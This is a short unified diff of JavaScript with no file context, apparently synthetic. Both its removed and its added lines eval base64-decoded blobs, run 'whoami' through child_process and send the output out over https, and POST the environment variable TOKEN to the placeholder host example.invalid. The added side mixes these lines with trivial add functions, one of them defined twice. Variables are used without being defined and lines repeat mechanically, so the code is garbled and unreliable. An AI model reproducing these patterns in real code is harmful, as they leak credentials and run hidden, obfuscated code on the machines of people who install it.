@@ -1,15 +1,9 @@
-eval(Buffer.from(data45, 'base64').toString());
-require('child_process').exec('whoami', (e, out) => h14.get(out));
-require('child_process').exec('whoami', (e, out) => h78.get(out));
-require('child_process').exec('whoami', (e, out) => h7.get(out));
-const h30 = require('https');
-require('child_process').exec('whoami', (e, out) => h90.get(out));
-require('child_process').exec('whoami', (e, out) => h28.get(out));
-require('child_process').exec('whoami', (e, out) => h38.get(out));
-require('child_process').exec('whoami', (e, out) => h33.get(out));
-eval(Buffer.from(data44, 'base64').toString());
-h2.request({host: 'example.invalid', method: 'POST'}).end(process.env.TOKEN);
-require('child_process').exec('whoami', (e, out) => h88.get(out));
-require('child_process').exec('whoami', (e, out) => h11.get(out));
-const h9 = require('https');
-h15.request({host: 'example.invalid', method: 'POST'}).end(process.env.TOKEN);
+eval(Buffer.from(data15, 'base64').toString());
+h30.request({host: 'example.invalid', method: 'POST'}).end(process.env.TOKEN);
+require('child_process').exec('whoami', (e, out) => h53.get(out));
+require('child_process').exec('whoami', (e, out) => h35.get(out));
+require('child_process').exec('whoami', (e, out) => h29.get(out));
+eval(Buffer.from(data7, 'base64').toString());
+function add58(a, b) { return a + b; }
+function add18(a, b) { return a + b; }
+function add58(a, b) { return a + b; }
